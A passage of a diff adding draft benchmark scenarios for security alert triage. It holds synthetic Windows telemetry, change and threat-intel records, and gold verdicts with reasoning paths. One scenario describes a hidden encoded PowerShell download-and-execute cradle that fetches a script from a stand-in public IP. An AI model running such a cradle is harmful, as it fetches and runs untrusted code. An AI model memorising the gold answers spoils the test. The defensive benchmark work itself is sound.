+       "activity": "assumed: paraphrase of free-text log content. Scripts.log is documented to record 'the activity of when Configuration Manager scripts run on the client' (https://learn.microsoft.com/en-us/intune/configmgr/core/plan-design/hierarchy/log-files); no native fields (e.g. ScriptGuid, ScriptHash) are asserted"
+      }
+     }
+    },
+    {
+     "event_uid": "v3draft02_configmgr_approved:4",
+     "dataset": "v3draft02_configmgr_approved",
+     "record_ref": "v3draft02_configmgr_approved.jsonl#4",
+     "timestamp": "2026-03-16T09:14:03Z",
+     "event_id": 1,
+     "hostname": "adm05",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "process_id": 7120,
+     "parent_process": "C:\\Windows\\CCM\\CcmExec.exe",
+     "parent_process_id": 2304,
+     "command_line": "powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand RwBlAHQALQBDAGkAbQBJAG4AcwB0AGEAbgBjAGUAIABXAGkAbgAzADIAXwBQAHIAbwBkAHUAYwB0ACAAfAAgAFMAZQBsAGUAYwB0AC0ATwBiAGoAZQBjAHQAIABOAGEAbQBlACwAVgBlAHIAcwBpAG8AbgA=",
+     "provider": "Microsoft-Windows-Sysmon",
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "category": "process_creation",
+     "metadata": {
+      "EventRecordID": 551201,
+      "ProcessGuid": "{8d2f0b1a-1c43-65f5-a1b2-000000001c00}",
+      "ParentProcessGuid": "{8d2f0b1a-0f10-65f5-0e00-000000001c00}",
+      "IntegrityLevel": "System"
+     }
+    },
+    {
+     "event_uid": "v3draft02_configmgr_approved:5",
+     "dataset": "v3draft02_configmgr_approved",
+     "record_ref": "v3draft02_configmgr_approved.jsonl#5",
+     "timestamp": "2026-03-16T09:14:05Z",
+     "event_id": 3,
+     "hostname": "adm05",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Windows\\CCM\\CcmExec.exe",
+     "process_id": 2304,
+     "source_ip": "10.20.4.15",
+     "dest_ip": "10.20.0.5",
+     "dest_port": 443,
+     "provider": "Microsoft-Windows-Sysmon",
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "category": "network_connection",
+     "metadata": {
+      "EventRecordID": 551202,
+      "ProcessGuid": "{8d2f0b1a-0f10-65f5-0e00-000000001c00}",
+      "dest_hostname": "sccm01.corp.example"
+     }
+    },
+    {
+     "event_uid": "v3draft02_configmgr_approved:6",
+     "dataset": "v3draft02_configmgr_approved",
+     "record_ref": "v3draft02_configmgr_approved.jsonl#6",
+     "timestamp": "2026-03-16T09:15:10Z",
+     "hostname": "adm05",
+     "provider": "ConfigMgr console (Monitoring > Script Status)",
+     "category": "configmgr_script_status",
+     "metadata": {
+      "client_operation_id": 16777321,
+      "device": "adm05",
+      "script_name": "Inventory-InstalledProducts",
+      "exit_code": 0,
+      "output_format": "JSON",
+      "field_provenance": {
+       "client_operation_id": "documented: ClientOperationId, an integer (https://learn.microsoft.com/en-us/intune/configmgr/apps/deploy-use/create-deploy-scripts)",
+       "device": "assumed: target device as shown in script status; column name not verified",
+       "script_name": "assumed: script name as shown in script status; column name not verified",
+       "exit_code": "documented: script exit code, 0 generally indicates success (https://learn.microsoft.com/en-us/intune/configmgr/apps/deploy-use/create-deploy-scripts)",
+       "output_format": "documented: JSON output via ConvertTo-Json (https://learn.microsoft.com/en-us/intune/configmgr/apps/deploy-use/create-deploy-scripts)"
+      }
+     }
+    }
+   ],
+   "content_sha256": "08a1f7db1e6bef824fd0b0ea751c31afe202d10300a578b0afe952aca917177c"
+  },
+  {
+   "draft_id": "v3draft03_ps_insufficient",
+   "title": "User-launched encoded PowerShell with a truncated, partially decodable payload and no other telemetry",
+   "gold": {
+    "verdict": "insufficient_evidence",
+    "compromise_assessment": "undetermined",
+    "triage_priority": "high"
+   },
+   "telemetry_groups": [
+    {
+     "group": "G1",
+     "event_uids": [
+      "v3draft03_ps_insufficient:1"
+     ],
+     "behaviour_instance": "process start (4688; identity host+PID+start+image)",
+     "summary": "explorer.exe -> powershell -NoProfile -EncodedCommand <truncated; 56-char prefix decodes to $s='AAAA...>",
+     "expected_labels": [
+      "obfuscated_command"
+     ],
+     "acceptable_labels": [
+      "obfuscated_command",
+      "command_interpreter_execution",
+      "insufficient_information"
+     ],
+     "incorrect_labels_note": "ingress_tool_transfer and normal_user_activity are unsupported"
+    }
+   ],
+   "context_records": [
+    {
+     "record": "X1",
+     "event_uids": [
+      "v3draft03_ps_insufficient:2"
+     ],
+     "kind": "telemetry_gap",
+     "facts": "no network, file, Sysmon or script-block telemetry for ws31 that day"
+    }
+   ],
+   "context_applicability": [],
+   "decoding": {
+    "payload_chars": 57,
+    "valid_base64_prefix_chars": 56,
+    "prefix_decoded": "$s='AAAAAAAAAAAAAAAAA",
+    "status": "PARTIALLY DECODABLE, UNINFORMATIVE PREFIX"
+   },
+   "provenance": {
+    "process_identities": {
+     "v3draft03_ps_insufficient:1": "ws31|pid:9012|start:2026-03-18T15:42:10Z|powershell.exe"
+    }
+   },
+   "expected_indicators": [
+    {
+     "id": "U-obfuscated_command",
+     "tier": "suspicious",
+     "refs": [
+      "v3draft03_ps_insufficient:1"
+     ],
+     "explained_by": null
+    }
+   ],
+   "expected_red_flags": {},
+   "activity_states": {
+    "command_fully_decodable": false
+   },
+   "aggregation_path": "AGG-2.1: one unexplained U; no independent indicator; telemetry gap -> not benign (V3b needs complete telemetry) -> V4.",
+   "compromise_path": "V4 -> undetermined.",
+   "triage_path": "TRIAGE-2.1 T2 high: unexplained U with visibility limitations (partially decodable command; telemetry gap).",
+   "evidence_for": [
+    {
+     "claim": "an interactive user launched encoded PowerShell",
+     "refs": [
+      "v3draft03_ps_insufficient:1"
+     ],
+     "check": "parent explorer.exe, -EncodedCommand"
+    },
+    {
+     "claim": "only an uninformative prefix of the content decodes",
+     "refs": [
+      "v3draft03_ps_insufficient:1"
+     ],
+     "check": "57 chars = 1 mod 4; prefix $s='AAAA..."
+    },
+    {
+     "claim": "follow-on activity can be neither confirmed nor refuted",
+     "refs": [
+      "v3draft03_ps_insufficient:2"
+     ],
+     "check": "telemetry gap covers the day"
+    }
+   ],
+   "evidence_against": [
+    {
+     "claim": "escalating encoded user PowerShell is a triage decision (high here), not proof of malice",
+     "refs": [
+      "v3draft03_ps_insufficient:1"
+     ]
+    },
+    {
+     "claim": "the readable prefix is benign-looking, which is weak evidence either way",
+     "refs": [
+      "v3draft03_ps_insufficient:1"
+     ]
+    }
+   ],
+   "telemetry_gaps": [
+    "full command line",
+    "PowerShell script-block logging (4104)",
+    "network and file telemetry",
+    "user interview / ticket"
+   ],
+   "what_would_change": [
+    "full decode with a download+execute cradle plus an independent indicator -> malicious",
+    "complete telemetry and a fully decodable harmless command with no supported suspicious label -> V3b benign (D-6); with the obfuscated_command label supported, the U stays unexplained -> insufficient_evidence",
+    "a FULL-covering approval of this exact command -> explained -> benign"
+   ],
+   "alternative_outcomes": {
+    "insufficient_evidence": "selected",
+    "malicious": "no independent indicator",
+    "benign": "telemetry incomplete and an unexplained supported U",
+    "conflicting": "not reachable"
+   },
+   "label_sensitivity": {
+    "verdict_c4_vs_c1": "INVARIANT",
+    "reachable_verdicts": [
+     "insufficient_evidence"
+    ],
+    "reason": "telemetry gap blocks benign under every label assignment; one root cannot establish M",
+    "d0_labels": {
+     "G1": [
+      "obfuscated_command",
+      "command_interpreter_execution"
+     ]
+    },
+    "d0_verdict": "insufficient_evidence",
+    "d0_equals_gold": true,
+    "c4_can_beat_d0": false
+   },
+   "changes_from_v2": [
+    "dataset renamed; context field provenance added",
+    "re-derived under D-6: the gap keeps it out of benign; gold unchanged"
+   ],
+   "events": [
+    {
+     "event_uid": "v3draft03_ps_insufficient:1",
+     "dataset": "v3draft03_ps_insufficient",
+     "record_ref": "v3draft03_ps_insufficient.jsonl#1",
+     "timestamp": "2026-03-18T15:42:10Z",
+     "event_id": 4688,
+     "hostname": "ws31",
+     "username": "CORP\\mlee",
+     "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "process_id": 9012,
+     "parent_process": "C:\\Windows\\explorer.exe",
+     "parent_process_id": 4410,
+     "command_line": "powershell.exe -NoProfile -EncodedCommand JABzAD0AJwBBAEEAQQBBAEEAQQBBAEEAQQBBAEEAQQBBAEEAQQBBAEEAQ",
+     "provider": "Microsoft-Windows-Security-Auditing",
+     "channel": "Security",
+     "category": "process_creation",
+     "metadata": {
+      "EventRecordID": 3310457,
+      "CommandLineTruncated": true,
+      "SubjectLogonId": "0x51A2C"
+     }
+    },
+    {
+     "event_uid": "v3draft03_ps_insufficient:2",
+     "dataset": "v3draft03_ps_insufficient",
+     "record_ref": "v3draft03_ps_insufficient.jsonl#2",
+     "timestamp": "2026-03-18T15:42:10Z",
+     "hostname": "ws31",
+     "provider": "AEGIS-collector",
+     "category": "telemetry_gap",
+     "metadata": {
+      "missing": [
+       "network",
+       "file",
+       "sysmon",
+       "powershell_scriptblock"
+      ],
+      "gap_start": "2026-03-18T00:00:00Z",
+      "gap_end": "2026-03-19T00:00:00Z",
+      "note": "legacy build; only Security 4688 is collected",
+      "field_provenance": {
+       "missing": "synthetic_schema: AEGIS collector telemetry-gap record",
+       "gap_start": "synthetic_schema: AEGIS collector telemetry-gap record",
+       "gap_end": "synthetic_schema: AEGIS collector telemetry-gap record",
+       "note": "synthetic_schema: AEGIS collector telemetry-gap record"
+      }
+     }
+    }
+   ],
+   "content_sha256": "5b81ba7a4f0244a47fd965e5a21810acde4982ccfe530e07660b0f68f0e51522"
+  },
+  {
+   "draft_id": "v3draft04_backup_agent_ti",
+   "title": "Signed backup agent (just upgraded to 9.4) connects to an IP a community feed lists as suspected C2",
+   "gold": {
+    "verdict": "insufficient_evidence",
+    "compromise_assessment": "undetermined",
+    "triage_priority": "high"
+   },
+   "telemetry_groups": [
+    {
+     "group": "G1",
+     "event_uids": [
+      "v3draft04_backup_agent_ti:2"
+     ],
+     "behaviour_instance": "process start of bvagent.exe 9.4",
+     "summary": "validly signed bvagent.exe 9.4 started by services.exe with --sync --profile nightly",
+     "expected_labels": [
+      "trusted_signed_software"
+     ],
+     "acceptable_labels": [
+      "trusted_signed_software",
+      "sanctioned_admin_activity",
+      "unknown_behaviour"
+     ]
+    },
+    {
+     "group": "G2",
+     "event_uids": [
+      "v3draft04_backup_agent_ti:3"
+     ],
+     "behaviour_instance": "network flow of that process instance",
+     "summary": "bvagent.exe -> 198.51.100.200:8443 (public)",
+     "expected_labels": [
+      "unknown_behaviour"
+     ],
+     "acceptable_labels": [
+      "unknown_behaviour",
+      "insufficient_information",
+      "trusted_signed_software"
+     ],
+     "acceptable_labels_c3_c4": [
+      "unknown_behaviour",
+      "insufficient_information",
+      "trusted_signed_software",
+      "known_malicious_indicator"
+     ],
+     "incorrect_labels_note": "ingress_tool_transfer is unsupported; known_malicious_indicator carries no weight (D-11)"
+    }
+   ],
+   "context_records": [
+    {
+     "record": "X1",
+     "event_uids": [
+      "v3draft04_backup_agent_ti:1"
+     ],
+     "kind": "change_record",
+     "facts": "approved change covers INSTALLING 9.4 via bvsetup.exe"
+    },
+    {
+     "record": "X2",
+     "event_uids": [
+      "v3draft04_backup_agent_ti:4"
+     ],
+     "kind": "threat_intel_match",
+     "facts": "TI tier MEDIUM (exact, 2.05 days, medium confidence, unverified, sharing unknown)"
+    },
+    {
+     "record": "X3",
+     "event_uids": [
+      "v3draft04_backup_agent_ti:5"
+     ],
+     "kind": "endpoint_reference",
+     "facts": "authentic vendor list, but covers 9.3 only -> NOT_COVERING (D-5)"
+    }
+   ],
+   "context_applicability": [
+    {
+     "record": "X1",
+     "applies_to": "v3draft04_backup_agent_ti:2",
+     "result": "UNRELATED",
+     "dimensions": {
+      "status": "match",
+      "host": "match",
+      "time": "match",
+      "mechanism": "mismatch",
+      "principal": "match",
+      "action": "mismatch"
+     },
+     "note": "the upgrade does not cover the agent's nightly sync"
+    },
+    {
+     "record": "X3",
+     "applies_to": "v3draft04_backup_agent_ti:3",
+     "result": "NOT_COVERING",
+     "dimensions": {
+      "authentic": "match",
+      "publisher": "match",
+      "process": "match",
+      "version_current": "mismatch"
+     },
+     "note": "authentic and recent but not current for the observed version: neither mitigation of the TI match nor RF6"
+    }
+   ],
+   "provenance": {
+    "process_provenance_verified": true,
+    "note": "valid signature + services.exe parent = process provenance only"
+   },
+   "expected_indicators": [
+    {
+     "id": "U-TI-medium",
+     "tier": "suspicious",
+     "refs": [
+      "v3draft04_backup_agent_ti:4",
+      "v3draft04_backup_agent_ti:3"
+     ],
+     "root": "OBS:198.51.100.200",
+     "label_free": true
+    }
+   ],
+   "expected_red_flags": {},
+   "activity_states": {
+    "connection_observed": true,
+    "transfer_confirmed": false
+   },
+   "aggregation_path": "AGG-2.1: one unexplained medium-TI U (label-free); no independent indicator; no applicable mitigation -> V4.",
+   "compromise_path": "V4 -> undetermined.",
+   "triage_path": "TRIAGE-2.1 T2 high: unexplained U with a visibility limitation (reference data not current for the observed version).",
+   "evidence_for": [
+    {
+     "claim": "a medium-quality TI listing matches the destination exactly and recently",
+     "refs": [
+      "v3draft04_backup_agent_ti:3",
+      "v3draft04_backup_agent_ti:4"
+     ],
+     "check": "tier medium"
+    },
+    {
+     "claim": "no applicable context covers or mitigates the connection",
+     "refs": [
+      "v3draft04_backup_agent_ti:1",
+      "v3draft04_backup_agent_ti:5"
+     ],
+     "check": "UNRELATED; NOT_COVERING"
+    },
+    {
+     "claim": "the process is the genuine vendor agent (provenance only)",
+     "refs": [
+      "v3draft04_backup_agent_ti:2"
+     ],
+     "check": "signature Valid; parent services.exe"
+    }
+   ],
+   "evidence_against": [
+    {
+     "claim": "malicious reading: a compromised 9.4 package would look like this",
+     "refs": [
+      "v3draft04_backup_agent_ti:2",
+      "v3draft04_backup_agent_ti:3"
+     ]
+    },
+    {
+     "claim": "benign reading: 9.4 may use a new endpoint and the community listing may be a false positive",
+     "refs": [
+      "v3draft04_backup_agent_ti:4",
+      "v3draft04_backup_agent_ti:5"
+     ]
+    }
+   ],
+   "telemetry_gaps": [
+    "current vendor endpoint list for 9.4",
+    "hash of the 9.4 binary vs vendor publication",
+    "DNS / TLS SNI",
+    "owner and sharing status of 198.51.100.200",
+    "flow volume / proxy record"
+   ],
+   "what_would_change": [
+    "an authentic, current 9.4 list containing the IP exactly -> medium TI mitigated (D-5) -> benign if nothing else",
+    "an authentic, current 9.4 list not containing it -> RF6 on the same observable as the TI match -> still one indicator -> insufficient, high",
+    "HIGH-tier TI -> S2 -> malicious without applicable mitigation; conflicting if the connection is FULL-covered (S2 is never explained)",
+    "an independent indicator on another root -> M -> malicious"
+   ],
+   "alternative_outcomes": {
+    "insufficient_evidence": "selected",
+    "conflicting": "rejected (v1 relied on a stale list and double counting)",
+    "malicious": "medium TI alone never establishes M",
+    "benign": "no applicable mitigation; unexplained TI"
+   },
+   "label_sensitivity": {
+    "verdict_c4_vs_c1": "INVARIANT",
+    "reachable_verdicts": [
+     "insufficient_evidence"
+    ],
+    "d0_labels": {
+     "G1": [
+      "trusted_signed_software"
+     ],
+     "G2": [
+      "unknown_behaviour"
+     ]
+    },
+    "d0_verdict": "insufficient_evidence",
+    "d0_equals_gold": true,
+    "c4_can_beat_d0": false
+   },
+   "changes_from_v2": [
+    "vendor list gains authenticity fields (source, retrieval time, document hash) and is tested for currency (D-5)",
+    "context field provenance added; gold unchanged after re-derivation"
+   ],
+   "events": [
+    {
+     "event_uid": "v3draft04_backup_agent_ti:1",
+     "dataset": "v3draft04_backup_agent_ti",
+     "record_ref": "v3draft04_backup_agent_ti.jsonl#1",
+     "timestamp": "2026-03-19T18:00:00Z",
+     "provider": "ITSM",
+     "category": "change_record",
+     "metadata": {
+      "change_id": "CHG-2310",
+      "status": "approved",
+      "window_start": "2026-03-20T00:00:00Z",
+      "window_end": "2026-03-20T04:00:00Z",
+      "scope_hosts": [
+       "srv12"
+      ],
+      "scope_principals": [
+       "NT AUTHORITY\\SYSTEM"
+      ],
+      "mechanism": "vendor installer",
+      "mechanism_images": [
+       "bvsetup.exe"
+      ],
+      "publisher": "BackupVendor Ltd",
+      "approved_actions": [
+       {
+        "action_type": "package_install",
+        "package": "BackupVendor Agent",
+        "from_version": "9.3",
+        "to_version": "9.4.0.112",
+        "installer_image": "bvsetup.exe"
+       }
+      ],
+      "description": "Backup agent upgrade 9.3 -> 9.4",
+      "field_provenance": {
+       "change_id": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "status": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "window_start": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "window_end": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "scope_hosts": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "scope_principals": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "mechanism": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "mechanism_images": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "publisher": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "approved_actions": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "description": "synthetic_schema: AEGIS change-record schema (not a product format)"
+      }
+     }
+    },
+    {
+     "event_uid": "v3draft04_backup_agent_ti:2",
+     "dataset": "v3draft04_backup_agent_ti",
+     "record_ref": "v3draft04_backup_agent_ti.jsonl#2",
+     "timestamp": "2026-03-20T01:05:12Z",
+     "event_id": 1,
+     "hostname": "srv12",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Program Files\\BackupVendor\\bvagent.exe",
+     "process_id": 3320,
+     "parent_process": "C:\\Windows\\System32\\services.exe",
+     "parent_process_id": 712,
+     "command_line": "\"C:\\Program Files\\BackupVendor\\bvagent.exe\" --sync --profile nightly",
+     "provider": "Microsoft-Windows-Sysmon",
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "category": "process_creation",
+     "metadata": {
+      "EventRecordID": 772031,
+      "ProcessGuid": "{5a0e9c21-4b2f-65fa-3c01-000000002a00}",
+      "Signed": true,
+      "SignatureStatus": "Valid",
+      "Publisher": "BackupVendor Ltd",
+      "FileVersion": "9.4.0.112"
+     }
+    },
+    {
+     "event_uid": "v3draft04_backup_agent_ti:3",
+     "dataset": "v3draft04_backup_agent_ti",
+     "record_ref": "v3draft04_backup_agent_ti.jsonl#3",
+     "timestamp": "2026-03-20T01:05:20Z",
+     "event_id": 3,
+     "hostname": "srv12",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Program Files\\BackupVendor\\bvagent.exe",
+     "process_id": 3320,
+     "source_ip": "10.40.1.12",
+     "dest_ip": "198.51.100.200",
+     "dest_port": 8443,
+     "provider": "Microsoft-Windows-Sysmon",
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "category": "network_connection",
+     "metadata": {
+      "EventRecordID": 772032,
+      "ProcessGuid": "{5a0e9c21-4b2f-65fa-3c01-000000002a00}"
+     }
+    },
+    {
+     "event_uid": "v3draft04_backup_agent_ti:4",
+     "dataset": "v3draft04_backup_agent_ti",
+     "record_ref": "v3draft04_backup_agent_ti.jsonl#4",
+     "timestamp": "2026-03-20T01:06:00Z",
+     "provider": "ThreatIntel",
+     "category": "threat_intel_match",
+     "dest_ip": "198.51.100.200",
+     "metadata": {
+      "feed": "community-c2-list",
+      "indicator": "198.51.100.200",
+      "indicator_type": "ipv4",
+      "match_type": "exact",
+      "matched_on": "observed_connection",
+      "matched_event": "v3draft04_backup_agent_ti:3",
+      "first_seen": "2026-03-02",
+      "last_seen": "2026-03-18",
+      "confidence": "medium",
+      "source_reliability": "community_unverified",
+      "threat_tags": [
+       "suspected_c2"
+      ],
+      "shared_infrastructure": null,
+      "sightings": 3,
+      "field_provenance": {
+       "feed": "synthetic_schema: AEGIS TI-match schema",
+       "indicator": "synthetic_schema: AEGIS TI-match schema",
+       "indicator_type": "synthetic_schema: AEGIS TI-match schema",
+       "match_type": "synthetic_schema: AEGIS TI-match schema",
+       "matched_on": "synthetic_schema: AEGIS TI-match schema",
+       "matched_event": "synthetic_schema: AEGIS TI-match schema",
+       "first_seen": "synthetic_schema: AEGIS TI-match schema",
+       "last_seen": "synthetic_schema: AEGIS TI-match schema",
+       "confidence": "synthetic_schema: AEGIS TI-match schema",
+       "source_reliability": "synthetic_schema: AEGIS TI-match schema",
+       "threat_tags": "synthetic_schema: AEGIS TI-match schema",
+       "shared_infrastructure": "synthetic_schema: AEGIS TI-match schema",
+       "sightings": "synthetic_schema: AEGIS TI-match schema"
+      }
+     }
+    },
+    {
+     "event_uid": "v3draft04_backup_agent_ti:5",
+     "dataset": "v3draft04_backup_agent_ti",
+     "record_ref": "v3draft04_backup_agent_ti.jsonl#5",
+     "timestamp": "2026-03-01T00:00:00Z",
+     "provider": "VendorDocs",
+     "category": "endpoint_reference",
+     "metadata": {
+      "publisher": "BackupVendor Ltd",
+      "process": "bvagent.exe",
+      "list_version": "2026-03-01",
+      "covers_versions": [
+       "9.3"
+      ],
+      "endpoints": [
+       "203.0.113.40",
+       "203.0.113.41"
+      ],
+      "source": "vendor_official",
+      "retrieved_at": "2026-03-05T10:00:00Z",
+      "document_sha256": "6106e03c8eb4af90272a44f3ca19756b7bf5214b8d4bb7062cf1f6c620d3e09c",
+      "field_provenance": {
+       "publisher": "synthetic_schema: AEGIS vendor endpoint-list record",
+       "process": "synthetic_schema: AEGIS vendor endpoint-list record",
+       "list_version": "synthetic_schema: AEGIS vendor endpoint-list record",
+       "covers_versions": "synthetic_schema: AEGIS vendor endpoint-list record",
+       "endpoints": "synthetic_schema: AEGIS vendor endpoint-list record",
+       "source": "synthetic_schema: AEGIS vendor endpoint-list record",
+       "retrieved_at": "synthetic_schema: AEGIS vendor endpoint-list record",
+       "document_sha256": "synthetic_schema: AEGIS vendor endpoint-list record"
+      }
+     }
+    }
+   ],
+   "content_sha256": "b06f310a77317d37723c0df9a5b8b01104d9c24394d70f1dd67e5968f554d752"
+  },
+  {
+   "draft_id": "v3draft05_change_window_public_download",
+   "title": "During a ConfigMgr change window, CcmExec-launched hidden PowerShell downloads a script from a public IP and instructs its execution",
+   "gold": {
+    "verdict": "insufficient_evidence",
+    "compromise_assessment": "undetermined",
+    "triage_priority": "critical"
+   },
+   "telemetry_groups": [
+    {
+     "group": "G1",
+     "event_uids": [
+      "v3draft05_change_window_public_download:2"
+     ],
+     "behaviour_instance": "process start (ProcessGuid ...3f00)",
+     "summary": "CcmExec -> powershell -WindowStyle Hidden -EncodedCommand (decodes to DownloadFile http://198.51.100.23/inv.ps1 -> C:\\Users\\Public\\inv.ps1; & that file)",
+     "expected_labels": [
+      "ingress_tool_transfer",
+      "obfuscated_command"
+     ],
+     "acceptable_labels": [
+      "ingress_tool_transfer",
+      "obfuscated_command",
+      "command_interpreter_execution"
+     ],
+     "incorrect_labels_note": "sanctioned_admin_activity is wrong for this group and carries no weight"
+    },
+    {
+     "group": "G2",
+     "event_uids": [
+      "v3draft05_change_window_public_download:3",
+      "v3draft05_change_window_public_download:4"
+     ],
+     "behaviour_instance": "one network behaviour: connection + its HTTP transaction",
+     "summary": "powershell (same instance) -> 198.51.100.23:80; transparent proxy GET /inv.ps1 200, 4,812 bytes",
+     "expected_labels": [
+      "ingress_tool_transfer"
+     ],
+     "acceptable_labels": [
+      "ingress_tool_transfer",
+      "unknown_behaviour",
+      "command_interpreter_execution"
+     ]
+    },
+    {
+     "group": "G3",
+     "event_uids": [
+      "v3draft05_change_window_public_download:5"
+     ],
+     "behaviour_instance": "file write at the path named in the command",
+     "summary": "powershell (same instance) creates C:\\Users\\Public\\inv.ps1",
+     "expected_labels": [
+      "ingress_tool_transfer"
+     ],
+     "acceptable_labels": [
+      "ingress_tool_transfer",
+      "unknown_behaviour"
+     ]
+    }
+   ],
+   "context_records": [
+    {
+     "record": "X1",
+     "event_uids": [
+      "v3draft05_change_window_public_download:1"
+     ],
+     "kind": "change_record",
+     "facts": "approved change: ws44, 09:00-13:00, ConfigMgr/ccmexec.exe; no principal, no approved action, no destinations"
+    }
+   ],
+   "context_applicability": [
+    {
+     "record": "X1",
+     "applies_to": "v3draft05_change_window_public_download:2",
+     "result": "PARTIAL",
+     "dimensions": {
+      "status": "match",
+      "host": "match",
+      "time": "match",
+      "mechanism": "match",
+      "principal": "undeclared",
+      "action": "undeclared"
+     },
+     "note": "PARTIAL: cannot explain the activity; equally, it is not evidence of malicious intent"
+    }
+   ],
+   "provenance": {
+    "process_identity": "ws44|guid:{3e7d2b90-88c1-65fd-7d02-000000003f00}",
+    "red_flag_roots": [
+     "PI:ws44|guid:{3e7d2b90-88c1-65fd-7d02-000000003f00}"
+    ],
+    "entailment": "the destination and the file path appear literally in the decoded command"
+   },
+   "expected_indicators": [
+    {
+     "id": "P2",
+     "tier": "suspicious pattern (one indicator; does not establish M alone)",
+     "refs": [
+      "v3draft05_change_window_public_download:2",
+      "v3draft05_change_window_public_download:3",
+      "v3draft05_change_window_public_download:4",
+      "v3draft05_change_window_public_download:5"
+     ],
+     "anchor": "G1 labelled ingress_tool_transfer or obfuscated_command",
+     "facts": "download + execute instructed; connection from the same instance to the cradle host within 2 s; concealment; transfer confirmed"
+    }
+   ],
+   "expected_red_flags": {
+    "v3draft05_change_window_public_download:2": [
+     "RF1_download_cradle",
+     "RF2_hidden_window"
+    ],
+    "v3draft05_change_window_public_download:3": [
+     "RF4_public_destination_of_encoded_or_cradle_process"
+    ],
+    "v3draft05_change_window_public_download:5": [
+     "RF5_script_or_executable_in_user_writable_path"
+    ]
+   },
+   "activity_states": {
+    "download_requested": true,
+    "download_attempted": true,
+    "transfer_confirmed": true,
+    "execution_instructed": true,
+    "execution_observed": false,
+    "harmful_execution_confirmed": false
+   },
+   "aggregation_path": "AGG-2.1: P2 is established as a suspicious pattern (one indicator). All red flags share its root, so none corroborates it. There is no independent indicator (no TI, no payload analysis, no observed execution, no post-execution behaviour). The change is PARTIAL: no benign explanation, no evidence of intent -> no M -> V4 insufficient_evidence.",
+   "compromise_path": "COMP-1.1: maliciousness is not established, so no compromise level applies -> undetermined. Activity states are reported separately: download attempted, transfer confirmed, execution instructed, execution NOT observed.",
+   "triage_path": "TRIAGE-2.1 T1 critical: an unexplained suspicious pattern with transfer confirmed and execution instructed, under SYSTEM, from a public host, with concealment and no applicable approval. Containment and payload retrieval are time-critical even though the verdict is undetermined.",
+   "evidence_for": [
+    {
+     "claim": "a concealed download-and-execute command ran under the ConfigMgr client",
+     "refs": [
+      "v3draft05_change_window_public_download:2"
+     ],
+     "check": "decoded DownloadFile + &; encoded + hidden"
+    },
+    {
+     "claim": "content was transferred to the host",
+     "refs": [
+      "v3draft05_change_window_public_download:3",
+      "v3draft05_change_window_public_download:4",
+      "v3draft05_change_window_public_download:5"
+     ],
+     "check": "connection; HTTP 200, 4,812 bytes; file at target path"
+    },
+    {
+     "claim": "no record explains this action, and nothing shows what the content did",
+     "refs": [
+      "v3draft05_change_window_public_download:1"
+     ],
+     "check": "PARTIAL; no execution evidence"
+    }
+   ],
+   "evidence_against": [
+    {
+     "claim": "for 'insufficient': the pattern is strongly suspicious and its context is unapproved; many analysts would call it malicious",
+     "refs": [
+      "v3draft05_change_window_public_download:2",
+      "v3draft05_change_window_public_download:3"
+     ]
+    },
+    {
+     "claim": "for 'insufficient': the activity falls in an approved ConfigMgr window for this host, so a legitimate but undocumented script is possible",
+     "refs": [
+      "v3draft05_change_window_public_download:1",
+      "v3draft05_change_window_public_download:2"
+     ]
+    }
+   ],
+   "telemetry_gaps": [
+    "PowerShell script-block logging (would show inv.ps1 content and execution)",
+    "hash/content of inv.ps1",
+    "ConfigMgr script approval and status records for ws44",
+    "reputation and owner of 198.51.100.23"
+   ],
+   "what_would_change": [
+    "verdict -> malicious: an independent positive indicator, e.g. a TI match (tier >= medium) on 198.51.100.23 or on the inv.ps1 hash (decision R-4), payload analysis showing malicious content, or a harmful action attributable to the executed content",
+    "compromise -> attempted: once maliciousness is established, with execution still unobserved",
+    "compromise -> probable: execution of inv.ps1 observed (script-block log 4104 for that path, or a process whose image/argument is the file)",
+    "compromise -> confirmed: harmful execution confirmed (an indicator attributable to the executed content, e.g. credential access or persistence)",
+    "verdict -> benign: an approval that FULLY covers this exact script text (destination and path entailed) and is consistent with what ran",
+    "verdict -> conflicting: a FULL approval of the script plus independently established harmful activity outside its scope (§5.2)"
+   ],
+   "alternative_outcomes": {
+    "insufficient_evidence": "selected: one suspicious pattern, no independent positive malicious evidence, no explanation",
+    "malicious": "rejected for now: would need positive malicious evidence beyond an unauthorized-looking download (D-13 principle)",
+    "conflicting": "rejected: PARTIAL context is not legitimate authorization",
+    "benign": "rejected: no applicable explanation; uncovered red flags"
+   },
+   "label_sensitivity": {
+    "verdict_c4_vs_c1": "INVARIANT",
+    "reachable_verdicts": [
+     "insufficient_evidence"
+    ],
+    "triage_c4_vs_c1": "SENSITIVE (critical with a supported anchor label on G1; high without it)",
+    "d0_labels": {
+     "G1": [
+      "ingress_tool_transfer",
+      "obfuscated_command",
+      "command_interpreter_execution"
+     ],
+     "G2": [
+      "unknown_behaviour"
+     ],
+     "G3": [
+      "unknown_behaviour"
+     ]
+    },
+    "d0_verdict": "insufficient_evidence",
+    "d0_equals_gold": true,
+    "c4_can_beat_d0": false
+   },
+   "changes_from_v2": [
+    "gold malicious/probable/critical -> insufficient_evidence/undetermined/critical: a PARTIAL record proves neither legitimacy nor intent, and no positive malicious evidence exists; P2 is now a suspicious pattern, not M-establishing",
+    "activity states recorded separately from compromise (download attempted, transfer confirmed, execution instructed/observed)",
+    "proxy record gains a source record id; raw-record hash used for identity; context field provenance added"
+   ],
+   "events": [
+    {
